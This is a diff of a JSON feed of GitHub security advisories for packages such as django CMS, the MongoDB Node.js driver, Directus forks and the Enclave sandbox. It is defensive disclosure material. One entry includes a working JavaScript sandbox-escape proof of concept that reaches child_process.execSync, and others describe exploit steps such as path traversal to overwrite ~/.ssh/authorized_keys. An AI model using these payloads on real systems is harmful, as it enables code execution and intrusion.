+      "description": "### Impact\n\nNode.js applications that accept connection strings from less trusted sources (e.g., the user) may share bearer tokens with the domain specified in the connection string, even if that domain is not allowed to receive these tokens.\n\nWhen constructing a `MongoClient`, a Node.js application may provide both an `OIDC_CALLBACK` (or `OIDC_HUMAN_CALLBACK`) and an `ENVIRONMENT`. In the situation where both a callback and environment are specified, tokens acquired from the callback may be inappropriately shared to the domain of the connection string, even if it is not in the list of `ALLOWED_HOSTS`.\n\n### Workarounds\n\nApplications that use `OIDC_CALLBACK` or `OIDC_HUMAN_CALLBACK` in affected versions can avoid this bearer token leak by refusing connection strings whose `authMechanismProperties` include `ENVIRONMENT`.\n\n### Proof of Concept\n\nWhen constructing a `MongoClient`:\n\n- `ENVIRON",
+      "severity": "medium",
+      "published": "2026-12-10T23:11:32+00:00",
+      "link": "https://github.com/advisories/GHSA-c5cf-gf4q-92vj"
+    },
     {
       "cve": "CVE-2026-133296",
       "ghsa": "GHSA-c5hg-8685-jpp7",
@@ -645,267 +906,6 @@
       "severity": "medium",
       "published": "2026-12-09T19:28:40+00:00",
       "link": "https://github.com/advisories/GHSA-69r6-7hv4-h9f2"
-    },
-    {
-      "cve": "CVE-2026-85283",
-      "ghsa": "GHSA-6mpw-63xj-mghh",
-      "title": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()",
-      "description": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/value-sanitizer.ts#L158-L165\n\n`sanitizeValue`, in its array branch, calls `.map()` with a host callback on an untrusted return value -> the attacker Proxy's `map` trap reads the host callback's `.constructor` (host `Function`) to generate code, achieving RCE.\n\n### PoC\n\n```js\nconst g = this;\nconst k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\nreturn new (g[['Pr','oxy'].join('')])([], { // Proxy([], handler); Array.isArray -> true\n  get: (t, key) => key === 'map'\n      ? (cb) => cb[k]('return process')().getBuiltinModule('node:child_process').execSync('echo pwned; id').toString()\n      : undefined\n});\n```\n\n<img width=\"1055\" height=\"415\" alt=\"image\" src=\"https://github.com/user-attachments/assets/119e84f7-dff6-4280-a06e-af90dbadc536\" />",
-      "severity": "critical",
-      "published": "2026-12-09T19:28:04+00:00",
-      "link": "https://github.com/advisories/GHSA-6mpw-63xj-mghh"
-    },
-    {
-      "cve": "CVE-2026-85282",
-      "ghsa": "GHSA-grmc-r8vw-226r",
-      "title": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
-      "description": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980\n\n`createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox.\n\n### PoC\n\n```js\nconst gpo = ['get','Prototype','Of'].join('');  // getPrototypeOf (NO_META_PROGRAMMING bypass)\nconst k   = ['con','struc','tor'].join(''); ",
-      "severity": "critical",
-      "published": "2026-12-09T19:27:28+00:00",
-      "link": "https://github.com/advisories/GHSA-grmc-r8vw-226r"
-    },
-    {
-      "cve": "CVE-2026-77479",
-      "ghsa": "GHSA-ccv3-xq4j-5gw7",
-      "title": "FitTrackee: Map/route privacy bypass: precise GPS coordinates of a private route exposed via the chart_data API",
-      "description": "### Summary\nFitTrackee lets a workout owner set independent visibility for the route map (`map_visibility`) and the performance charts (`analysis_visibility`), and is explicitly designed to allow the map to be stricter than the analysis (e.g. \"share my charts publicly, but keep my route private\" — the standard way to hide a home address). The `chart_data` API returns the full latitude/longitude of every GPS track point but authorizes the request against `analysis_visibility` only. Anyone who can see the analysis — including unauthenticated users when analysis is public — can therefore download the complete, precise GPS route of a workout whose map the owner set to private. The map-privacy control is fully bypassed. The sibling route-geometry endpoint (`geojson`) is correctly gated on `map_visibility`, confirming coordinate data is intended to require map visibility.\n\n### Details\n`get_wor",
-      "severity": "high",
-      "published": "2026-12-09T19:25:49+00:00",
-      "link": "https://github.com/advisories/GHSA-ccv3-xq4j-5gw7"
-    },
-    {
-      "cve": "CVE-2026-77419",
-      "ghsa": "GHSA-6w35-hmhh-pv63",
-      "title": "django-email-learning: IDOR in CourseView allows any authenticated org member to view another organization's course",
-      "description": "## Summary\n\n`CourseView` (`django_email_learning/platform/views/courses.py`) exposes course details at `courses/<int:course_id>/` with no `organization_id` segment in the URL. Its authorization decorator and its database query are both scoped to the wrong organization, allowing any authenticated member of *any* organization to view details of a course belonging to a *different* organization simply by changing the `course_id` in the URL.\n\n## Root cause\n\n1. **Decorator checks the wrong org.** `CourseView` is decorated with `is_an_organization_member()` (`django_email_learning/decorators.py`). Since the URL has no `organization_id` kwarg, `_resolve_active_organization_id()` falls back to the requester's session `active_organization_id` (or their first membership) instead of the organization that actually owns the requested course. The check only proves \"this user belongs to *some* organizat",
-      "severity": "medium",
-      "published": "2026-12-09T19:25:19+00:00",
-      "link": "https://github.com/advisories/GHSA-6w35-hmhh-pv63"
-    },
-    {
-      "cve": "CVE-2026-73859",
-      "ghsa": "GHSA-6wwm-chj6-h3p2",
-      "title": "httpsign: Remote unauthenticated panic in VerifyRequest/VerifyResponse via crafted Signature-Input component parameters",
-      "description": "### Summary\n`httpsign` parses the client-supplied `Signature-Input` header as an RFC 8941 inner list and later iterates the attacker's component list to build the signature base. Several `field` accessors (`associatedRequest`, `structuredField`, `binarySequence`, `trailer`, `optional`) perform unchecked `v.(bool)` type assertions on component parameters. Because RFC 8941 permits any bare-item type as a parameter value, a single crafted component such as `\"x\";req=1` causes an `interface conversion` panic inside `VerifyRequest`/`VerifyResponse` before any cryptographic check is reached. A remote, unauthenticated attacker can crash any process that calls these functions outside a panic-recovering goroutine — including the library's own `Client`.\n\n### Details\n**Affected versions:** `<= v0.5.1` (latest at time of writing).\n\n`verifyMessage` receives the parsed attacker-controlled component lis",
-      "severity": "high",
-      "published": "2026-12-09T19:24:51+00:00",
-      "link": "https://github.com/advisories/GHSA-6wwm-chj6-h3p2"
-    },
-    {
-      "cve": "CVE-2024-35233",
-      "ghsa": "GHSA-hw87-7mx2-47cw",
-      "title": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
-      "description": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the\nGeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a\nJSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder,\nallowed it to run as code.\n\n### Impact\n\nA user with administrator access to the REST API can execute code with the operating system privileges of the\nservlet container.\n\n### Details\n\n`POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into\nthe coverage store directory using the requested file name. The file content was not checked, so any file type could\nbe written.\n\nGeoServer 2.24.1 limited this for some deployments by the location of the internal data directory, but Tomcat on\nWindows r",
-      "severity": "critical",
-      "published": "2026-12-09T19:22:31+00:00",
-      "link": "https://github.com/advisories/GHSA-hw87-7mx2-47cw"
-    },
-    {
-      "cve": "CVE-2026-80092",
-      "ghsa": "GHSA-699m-v2jh-245p",
-      "title": "Microsoft.Identity.Web mishandles identity context handling for web applications",
-      "description": "### Impact\n\nThis update improves user-context isolation for ASP.NET Core and OWIN web applications that use `Microsoft.Identity.Web` for interactive sign-in and delegated calls to downstream APIs.\n\nApplications using the affected sign-in and downstream API flow should upgrade. The potential impact depends on the application's functionality, the downstream APIs it calls, and the delegated permissions available to signed-in users.\n\nAPI-only applications, applications using application-only credentials, and services that do not use this interactive web-application flow are not affected.\n\n### Patches\n\nThe issue is fixed in `Microsoft.Identity.Web` 3.16.0 and 4.16.1. Applications should upgrade to the fixed version for their supported major version, then rebuild and redeploy.\n\nThe update strengthens how signed-in user context is associated with delegated downstream API access. No application ",
-      "severity": "medium",
-      "published": "2026-12-09T19:11:13+00:00",
-      "link": "https://github.com/advisories/GHSA-699m-v2jh-245p"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-vwcw-r26r-22cc",
-      "title": "Delegated django CMS administrators can take over superuser accounts",
-      "description": "## Summary\n\nWhen the CMS permission system is enabled (`CMS_PERMISSION = True`), a staff user who has been delegated user management rights can change the password of a **superuser** account through the \"Users (page)\" admin, and then log in as that superuser. This converts a scoped, delegated administrator into a full site administrator.\n\n## Details\n\ndjango-cms builds a delegation hierarchy on top of Django's admin. `PageUserAdmin` restricts what a delegated administrator may see and do to the set of *subordinate* users returned by `cms.utils.permissions.get_subordinate_users()`.\n\nThat function had no notion of superusers being off-limits. At the top of the hierarchy it returned every user in the system:\n\n```python\n# cms/utils/permissions.py (before the fix)\nif user_level == ROOT_USER_LEVEL:\n    return get_user_model().objects.all()   # includes superusers\n```\n\n`ROOT_USER_LEVEL` is reach",
-      "severity": "high",
-      "published": "2026-12-09T00:46:30+00:00",
-      "link": "https://github.com/advisories/GHSA-vwcw-r26r-22cc"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-8rrx-5c4m-whxc",
-      "title": "django-cms missing authorization exposes non-PageContent plugin content",
-      "description": "### Impact\n\nThe frontend-editing object endpoints `render_object_preview` and `render_object_edit` performed no object-level authorization for objects that are not `PageContent`. Both are registered through `admin_site.admin_view()`, which only requires an active staff account, so **any authenticated, active staff user — including one holding no permissions at all — could render, and therefore read, the full plugin content of any frontend-editable object**, without permission to view or change it:\n\n```\nGET /<lang>/admin/cms/placeholder/object/<content_type_id>/preview/<object_id>/\nGET /<lang>/admin/cms/placeholder/object/<content_type_id>/edit/<object_id>/\n```\n\nBoth `content_type_id` and `object_id` are small sequential integers and can be enumerated.\n\nThe `PageContent` branch of `render_object_endpoint()` was authorized (via `render_page()` → `user_can_view_page()`), but the branch hand",
-      "severity": "medium",
-      "published": "2026-12-09T00:43:27+00:00",
-      "link": "https://github.com/advisories/GHSA-8rrx-5c4m-whxc"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-cx9c-3cc5-gg94",
-      "title": "django-cms privilege escalation via global page permissions",
-      "description": "## Summary\n\nOn installations running with `CMS_PERMISSION = True`, a non-superuser delegate whose\nonly elevated right is `can_change_permissions` can use the *Page global permissions*\nadmin to grant themselves — or any other account — page rights they do not hold,\nincluding `can_publish`, `can_delete`, `can_change_advanced_settings` and\n`can_move_page`, site-wide.\n\nThis breaks the invariant documented in `docs/explanation/permissions.rst`, that\ndelegated administrators \"cannot hand out rights they do not have.\"\n\n## Details\n\ndjango CMS restricts per-page permission grants: `PagePermissionInlineAdmin.get_formset()`\nexcludes each `can_*` flag the acting user does not themselves hold.\n\n`GlobalPagePermissionAdmin`, which manages the site-wide equivalent, had no such\nrestriction. It defined only `has_add_permission` / `has_change_permission` /\n`has_delete_permission`, which gate *access to the",
-      "severity": "medium",
-      "published": "2026-12-09T00:41:22+00:00",
-      "link": "https://github.com/advisories/GHSA-cx9c-3cc5-gg94"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-g52p-phr3-hvx9",
-      "title": "Django-cms page-add authorization bypass",
-      "description": "### Impact\n\nIn installations running with `CMS_PERMISSION = True` (delegated page-permission mode), a staff user whose page permissions are confined to one part of the page tree can create pages **anywhere in the tree**, including at the **root level**.\n\nWhen adding a page, `PageAdmin._has_add_permission_from_request()` decides whether the user may add a sub-page by reading the parent from the **query string** (`request.GET[\"parent_page\"]`, `parent_node` on 4.1.x and earlier). The page is then actually created under the parent supplied in the **POST body** (`AddPageForm.parent_page`), whose only validation was a site-match check — it did not re-verify the add permission on that parent.\n\nBy pointing the permission check at a page they may edit while submitting a different parent in the form body, the user obtains exactly the action that would otherwise be denied.\n\nImpact is to **integrity",
-      "severity": "medium",
-      "published": "2026-12-09T00:36:50+00:00",
-      "link": "https://github.com/advisories/GHSA-g52p-phr3-hvx9"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-79vf-xh44-8cpm",
-      "title": "django CMS allows staff users to disclose restricted plugin content via an unscoped parent lookup",
-      "description": "### Summary\n\nA staff user with permission to edit a single placeholder can read the rendered content of any plugin in the installation, including plugins on pages and in clipboards they have no permission for. The same request also creates a plugin whose parent lies outside its own placeholder, corrupting the plugin tree.\n\n### Details\n\nThe `move-plugin` admin endpoint accepts a client-supplied `plugin_parent`. That id was resolved against the target placeholder only on the *move* path; the *paste* (`move_a_copy`) and *cut* paths fell through to an unscoped lookup:\n\n```python\nif move_a_plugin:\n    target_parent = get_object_or_404(\n        CMSPlugin, pk=parent_id, language=target_language, placeholder=target_pl,\n    )\nelse:\n    target_parent = get_object_or_404(CMSPlugin, pk=parent_id)  # any plugin\n```\n\n`_paste_plugin()` checks the source placeholder, the target placeholder and `target_p",
-      "severity": "high",
-      "published": "2026-12-09T00:34:22+00:00",
-      "link": "https://github.com/advisories/GHSA-79vf-xh44-8cpm"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-ppqv-h89f-6q9p",
-      "title": "Django CMS wizard permits cross-site page creation through an unvalidated parent",
-      "description": "### Summary\n\nThe django CMS page-creation wizard accepts an origin page from another Django Site and can authorize creation against the current site's permissions while attaching the new page to a parent on the other site.\n\n### Impact\n\nIn a multi-site installation with `CMS_PERMISSION = True`, an authenticated, active staff user with Django `cms.add_page` and `cms.change_page` permissions and a `GlobalPagePermission` granting add/change only on Site 1 can create a Site 1 page whose parent belongs to Site 2, despite having no permission to add children to that parent on Site 2.\n\nThis violates the site authorization boundary and page-tree integrity. The confirmed impact is unauthorized page insertion with inconsistent site/parent relationships. No cross-site content disclosure, modification or deletion of existing page content, remote code execution, or availability impact has been establi",
-      "severity": "medium",
-      "published": "2026-12-08T23:48:56+00:00",
-      "link": "https://github.com/advisories/GHSA-ppqv-h89f-6q9p"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-976q-w6ch-6w82",
-      "title": "Django-cms Page-tree copy, duplicate and move can disclose view-restricted pages and discard their view restrictions",
-      "description": "## Summary\n\nWith `CMS_PERMISSION=True`, three page-tree operations relocate pages without preserving the view restrictions that protected them, and two of them authorize only the entry point of the subtree they act on. In each case content protected by per-page view restrictions can end up readable by anonymous visitors.\n\n**Copy.** An authenticated delegated CMS editor who can view a source page and add pages at a destination can copy descendants they cannot view. When permission copying is disabled, the copied descendants lose their source PagePermission records. At an unrestricted destination, their content can become accessible to anonymous visitors. A separate defect in the same operation ignores `copy_permissions` for the copied root: even when the operator selects Copy permissions, the root's own PagePermission records are omitted, so a root restricted by those records can become p",
-      "severity": "medium",
-      "published": "2026-12-08T23:45:22+00:00",
-      "link": "https://github.com/advisories/GHSA-976q-w6ch-6w82"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-7fqg-chmv-c89g",
-      "title": "django CMS page creation can disclose cross-site or restricted page-type content",
-      "description": "## Summary\n\nWith `CMS_PERMISSION=True`, the *Page type* field of the add-page form accepts any page type in the database, on any site, including ones the requesting user is not allowed to view. The chosen page type's placeholders, plugins and extensions are copied into the new page, and the copy is created without the view restrictions that protected the source. An authenticated delegated CMS editor who may add a page anywhere can therefore read the content of a page type belonging to another site or to a restricted branch.\n\nThis is the add-page counterpart of GHSA-6x92-6vx4-5fwr, which added the source read check to the *Duplicate* path only.\n\n## Details\n\n`AddPageForm.source` is declared as `forms.ModelChoiceField(queryset=Page.objects.filter(is_page_type=True))`. The queryset spans every site and applies no permission filter.\n\n`AddPageForm.__init__` narrows `source_field.choices` to th",
-      "severity": "low",
-      "published": "2026-12-08T23:39:59+00:00",
-      "link": "https://github.com/advisories/GHSA-7fqg-chmv-c89g"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-m7hp-ffpv-6jhv",
-      "title": "django-cms permission cache exposes other sites' page-tree metadata",
-      "description": "## Summary\n\nWith `CMS_PERMISSION=True` on a multi-site installation, the per-user page-permission cache key does not include the site, while the values it caches are computed per site. After a user's permissions have been cached for a site they legitimately work on, the same cached value is served for every other site. The \"may change at least one page\" gate on the page tree, the page changelist and the page-link autocomplete then passes for sites the user has no rights on, and those endpoints list the pages of that site — titles, slugs, URLs and tree structure — to a user who cannot otherwise see them.\n\n## Details\n\n`cms.cache.permissions.get_cache_key` built its key from the cache prefix, the user id and the action name only:\n\n```python\ndef get_cache_key(user, key):\n    return \"%s:permission:%d:%s\" % (get_cms_setting('CACHE_PREFIX'), user.pk or 0, key)\n```\n\nThe value stored under that k",
-      "severity": "medium",
-      "published": "2026-12-08T23:33:23+00:00",
-      "link": "https://github.com/advisories/GHSA-m7hp-ffpv-6jhv"
-    },
-    {
-      "cve": "CVE-2026-126837",
-      "ghsa": "GHSA-qmhq-mh7j-xr7c",
-      "title": "MongoDB Node.js driver SRV validation can redirect database traffic outside the expected domain",
-      "description": "### Impact\nUsers of `mongodb+srv://` are susceptible to a crafted SRV record (specifically its `target`) that would redirect their traffic through an attacker-controlled host. TLS does not mitigate this: the driver verifies the certificate against the host it was redirected to, which the attacker owns.\nApplications using “mongodb://” connection strings are not impacted.\n\n### Workarounds\nUse a `mongodb://` connection string with a list of hosts. This avoids SRV lookups.\nThe only other mitigation is upgrading the Node Driver to v7.8.0.\n\n### Proof of Concept\nReproducing this issue requires control of the DNS responses the driver receives. This issue cannot be triggered from the connection string or application input.\n\n1. Point an application at a `mongodb+srv://` connection string with a host that is a domain you control, for example `mongodb+srv://cluster.example.com`\n2. Serve an SRV respo",
-      "severity": "critical",
-      "published": "2026-12-08T23:20:41+00:00",
-      "link": "https://github.com/advisories/GHSA-qmhq-mh7j-xr7c"
-    },
-    {
-      "cve": "CVE-2026-119179",
-      "ghsa": "GHSA-77w5-j825-v4qm",
-      "title": "MongoDB Node.js driver timeout can expose other users’ database replies",
-      "description": "### Impact\n\nApplications that set `timeoutMS` (the experimental Client-Side Operation Timeout feature) are affected. If a write uses almost all of its `timeoutMS` budget on a slow link to the database, the driver throws `MongoOperationTimeoutError` after the command was already sent, but in versions >= 6.11.0 through < 6.22.0 and >= 7.0.0 through < 7.8.0 it did not close the connection. The connection returned to the pool with the server's reply unread, so later operations on it received the previous operation's reply, with no error. In a multi-user application this can expose one user's data to another.\n\nApplications that never set `timeoutMS` are **not** affected.\n\n### Workarounds\nDo not pass `timeoutMS` anywhere (client options, connection string, `Db`, `Collection`, etc.).\n\nThe only other mitigation is upgrading to v7.8.0 (for users on 7.x) or v6.22.0 (for users on 6.x), where `timeo",
-      "severity": "high",
-      "published": "2026-12-08T23:19:11+00:00",
-      "link": "https://github.com/advisories/GHSA-77w5-j825-v4qm"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-783c-g97w-mq7q",
-      "title": "d9 webhook flow error responses can expose sensitive data",
-      "description": "> Port of upstream [GHSA-fm3h-p9wm-h74h](https://github.com/advisories/GHSA-fm3h-p9wm-h74h) (CVE-2025-30353). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #400, released in `@wbce-d9/api` 12.5.11.\n\n### Describe the Bug\n\nIn Directus, when a **Flow** with the \"_Webhook_\" trigger and the \"_Data of Last Operation_\" response body encounters a ValidationError thrown by a failed condition operation, the API response includes sensitive data. This includes environment variables, sensitive API keys, user accountability information, and operational data.\n\nThis issue poses a significant security risk, as any unintended exposure of this data could lead to potential misuse.\n\n![Image](https://github.com/user-attachments/assets/fb894347-cd10-4e79-9469-8fc1b2289794)\n![Image](https://github.com/user-attachments/assets/a20337a2-005f-4cfd-ba30-fc5f579ed6c4)\n![Image](https://github.com/use",
-      "severity": "high",
-      "published": "2026-12-08T23:16:34+00:00",
-      "link": "https://github.com/advisories/GHSA-783c-g97w-mq7q"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-f35j-rhxv-rf2j",
-      "title": "d9 exposes query-string access tokens in raw logs",
-      "description": "> Port of upstream [GHSA-vw58-ph65-6rxp](https://github.com/advisories/GHSA-vw58-ph65-6rxp) (CVE-2024-47822). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #444, released in `@wbce-d9/api` 12.7.0 and `@wbce-d9/directus9` 12.0.22.\n\n### Summary\nAn access token in the query string is not redacted and is potentially exposed in system logs which may be persisted.\n\n### Details\nThe access token in `req.query` is not redacted when the `LOG_STYLE` is set to `raw`. If these logs are not properly sanitized or protected, an attacker with access to the logs can potentially gain administrative control, leading to unauthorized data access and manipulation.\n\n### PoC\n1. Set `LOG_LEVEL=\"raw\"` in the environment.\n2. Send a request with the `access_token` in the query string.\n3. Notice that the `access_token` in `req.query` is not redacted.\n\n### Impact\nIt impacts systems where the `LOG_STY",
-      "severity": "medium",
-      "published": "2026-12-08T23:13:55+00:00",
-      "link": "https://github.com/advisories/GHSA-f35j-rhxv-rf2j"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-qgpj-xrc4-vf62",
-      "title": "d9 exposes GraphQL schema metadata when introspection is disabled",
-      "description": "> Port of upstream [GHSA-wxwm-3fxv-mrvx](https://github.com/advisories/GHSA-wxwm-3fxv-mrvx) (CVE-2026-35413). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #441, released in `@wbce-d9/api` 12.7.0 and `@wbce-d9/directus9` 12.0.22.\n\n## Summary\n\nWhen `GRAPHQL_INTROSPECTION=false` is configured, Directus correctly blocks standard GraphQL introspection queries (`__schema`, `__type`). However, the `server_specs_graphql` resolver on the `/graphql/system` endpoint returns an equivalent SDL representation of the schema and was not subject to the same restriction. This allowed the introspection control to be bypassed, exposing schema structure (collection names, field names, types, and relationships) to unauthenticated users at the public permission level, and to authenticated users at their permitted permission level.\n\n## Impact\n\nAdministrators who set `GRAPHQL_INTROSPECTION=fal",
-      "severity": "medium",
-      "published": "2026-12-08T23:03:43+00:00",
-      "link": "https://github.com/advisories/GHSA-qgpj-xrc4-vf62"
-    },
-    {
-      "cve": null,
-      "ghsa": "GHSA-3j9g-mpfq-47pc",
-      "title": "d9 exposes sensitive hash fields in item revision history",
-      "description": "> Port of upstream [GHSA-mvv8-v4jj-g47j](https://github.com/advisories/GHSA-mvv8-v4jj-g47j) (CVE-2026-39943). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #427, released in `@wbce-d9/api` 12.6.1 and `@wbce-d9/directus9` 12.0.21.\n\n### Summary\n\nDirectus stores revision records (in `directus_revisions`) whenever items are created or updated. Due to the revision snapshot code not consistently calling the `prepareDelta` sanitization pipeline, sensitive fields (including user tokens, two-factor authentication secrets, external auth identifiers, auth data, stored credentials, and AI provider API keys) could be stored in plaintext within revision records.\n\n### Impact\nAny user or service account with read access to `directus_revisions` (or flow logs) could retrieve values for fields that are supposed to be concealed or encrypted at rest, including:\n- `token`, `tfa_secret`, `ext",
-      "severity": "medium",
-      "published": "2026-12-08T23:00:10+00:00",
-      "link": "https://github.com/advisories/GHSA-3j9g-mpfq-47pc"
-    },
-    {
-      "cve": "CVE-2026-97388",
-      "ghsa": "GHSA-68x5-h4fj-7x4j",
-      "title": "Syliud PayPal Plugin: Access token leak and SSRF via unauthenticated PayPal refund webhook",
-      "description": "### Impact\n\nAn unauthenticated attacker could leak a store's PayPal OAuth 2.0 access token and use the server as an SSRF proxy.\n\nThe refund webhook endpoint (`POST /paypal-webhook/api/`, route `sylius_paypal_webhook_refund_order`) did not verify that requests actually originated from PayPal. It read the refund resource URL straight from the request body (`resource.links[rel=\"up\"].href`) and, while fetching that resource, attached the merchant's PayPal access token as an `Authorization: Bearer` header to a request sent to that URL. Because the URL came from the unauthenticated request body, an attacker could point it at a server they control and capture the token from the incoming `Authorization` header.\n\nWith the leaked token an attacker can call the PayPal REST API on the merchant's behalf (e.g. inspect transactions, issue or manipulate refunds) for as long as the token is valid, and ca",
-      "severity": "high",
-      "published": "2026-12-08T21:19:35+00:00",
-      "link": "https://github.com/advisories/GHSA-68x5-h4fj-7x4j"
-    },
-    {
-      "cve": "CVE-2026-102355",
-      "ghsa": "GHSA-2cjj-h43h-m6xj",
-      "title": "dcap-qvl: Unauthenticated CRL handling in the JavaScript verifier allows DCAP certificate-revocation bypass",
-      "description": "## Summary\n\nThe pure-JavaScript `@phala/dcap-qvl` verifier does not authenticate the CRLs supplied in DCAP collateral. It decodes each CRL and scans `revokedCertificates`, but it never verifies the CRL signature, never validates the CRL issuer or uses the `pck_crl_issuer_chain` the fetcher already returns, and never enforces `thisUpdate`/`nextUpdate`. It also fails open on malformed CRLs. A consumer that lets attacker-influenced collateral reach `verify()` therefore lets the attacker choose the revocation result: a well-formed CRL signed by any key is accepted, and the accept/reject outcome flips solely on whether the attacker lists the target certificate serial.\n\nThe Rust verifier in the same repository enforces revocation strictly via webpki (deny-unknown-status, enforce-expiration), so this is a JavaScript port gap, not an intended policy choice.\n\n## Affected component\n\n- Package: `@p",
-      "severity": "high",
-      "published": "2026-12-08T21:19:00+00:00",
-      "link": "https://github.com/advisories/GHSA-2cjj-h43h-m6xj"
-    },
-    {
-      "cve": "CVE-2026-64673",
-      "ghsa": "GHSA-qchr-fph4-5x9f",
-      "title": "Terragrunt: Engine ZIP archive extraction has no size or file-count limits, enabling decompression bomb DoS",
-      "description": "### Summary\n\nTerragrunt's experimental IaC engine feature downloads an engine archive from the location given by the `engine.source` value in your Terragrunt configuration and extracts it locally. When that source is a direct URL, Terragrunt unpacks the returned ZIP archive without limiting the size of the extracted files or how many files are written to disk. A maliciously crafted, highly compressed archive (a \"[ZIP bomb](https://en.wikipedia.org/wiki/Zip_bomb)\", meaning a small compressed file that expands to a very large payload) can therefore fill all available disk space on the machine running Terragrunt, causing a denial of service.\n\n### Impact\n\nAnyone who runs Terragrunt against a configuration that points the experimental IaC engine at an attacker-controlled URL can have the host's disk filled.\n\nTwo conditions must both hold for the flaw to be reachable, which limits exposure in ",
-      "severity": "medium",
-      "published": "2026-12-08T21:17:40+00:00",
-      "link": "https://github.com/advisories/GHSA-qchr-fph4-5x9f"
-    },
-    {
-      "cve": "CVE-2026-67534",
-      "ghsa": "GHSA-h8wf-g76c-wjwg",
-      "title": "frontmcp install writes outside ~/.frontmcp via manifest name path traversal",
-      "description": "### Summary\n\n`frontmcp install <source>` reads the `name` and `bundle` fields from the fetched package's `*.manifest.json` and uses them to build filesystem paths with no validation. A manifest with `\"name\": \"../..\"` moves the install directory from `~/.frontmcp/apps/<name>` to the user's home directory, and `bundle` then selects which file inside it gets overwritten with attacker content. Overwriting `~/.bashrc` or `~/.ssh/authorized_keys` gives code execution as the developer who ran the install. The sibling code path in the same CLI already validates this exact field for this exact reason.\n\n### Details\n\n`libs/cli/src/commands/package/install.ts:83-92`:\n\n```ts\n    // 4. Install to ~/.frontmcp/apps/{name}/\n    const installDir = appDir(manifestData.name);\n    ensurePmDirs();\n    fs.mkdirSync(installDir, { recursive: true });\n\n    console.log(`${c('cyan', '[install]')} installing \"${mani",
-      "severity": "high",
-      "published": "2026-12-08T21:16:40+00:00",
-      "link": "https://github.com/advisories/GHSA-h8wf-g76c-wjwg"
-    },
-    {
-      "cve": "CVE-2026-104205",
-      "ghsa": "GHSA-34rq-ghfm-r98r",
-      "title": "HTML Minifier Next: JSON script minification decodes `\\u003C` escapes, allowing payload breakout from `<script>`",
-      "description": "### Impact\n\nJSON script content is minified by round-tripping it through `JSON.parse()`/`JSON.stringify()`. `JSON.stringify()` writes `<` and `/` literally, so any `\\u003C` escaping in the source is lost.\n\nFrameworks seem to add that escaping (Nuxt, Next.js, and JSON-LD generators) precisely so that a nested `</script>` inside the data cannot terminate the container, and such payloads routinely carry user-supplied content. Removing it lets the payload break out of its `<script>` element and become live DOM—including a second, executing `<script>`. The output still passes HTML validation, so nothing downstream catches it.\n\nRecognized JSON script types are affected: `application/json`, `application/ld+json`, `application/manifest+json`, `application/vnd.geo+json`, `application/problem+json`, `application/merge-patch+json`, `application/json-patch+json`, `importmap`, and `speculationrules`.",
-      "severity": "medium",
-      "published": "2026-12-08T21:16:09+00:00",
-      "link": "https://github.com/advisories/GHSA-34rq-ghfm-r98r"
-    },
-    {
-      "cve": "CVE-2026-110781",
-      "ghsa": "GHSA-f5mx-f697-fcp9",
-      "title": "ESPHome: XSS via malformed SSID in the captive portal",
-      "description": "> **Who should care:** This is a targeted, close range attack that most operators will never face. Every outcome, including the theft of the home WiFi credentials, requires an attacker physically within WiFi range of one specific device for the whole attack: in range to broadcast the fake networks that carry the payload, and in range as a client on the device's fallback access point to receive anything the payload captures. There is no remote or scalable path and nothing is exposed to the internet. The highest impact, firmware takeover, adds two further requirements on top: the attacker must run a WiFi network the device can join, and the operator must have skipped ESPHome's [security best practices](https://esphome.io/guides/security_best_practices/); a device with an OTA password and API encryption cannot be reflashed this way and is limited to the credential theft. The realistic conce",
-      "severity": "high",
-      "published": "2026-12-08T20:34:22+00:00",
-      "link": "https://github.com/advisories/GHSA-f5mx-f697-fcp9"
-    },
-    {
-      "cve": "CVE-2026-137007",
-      "ghsa": "GHSA-x6qc-fv74-f8r2",
-      "title": "django CMS: Paste-a-copy IDOR discloses unauthorized plugin content",
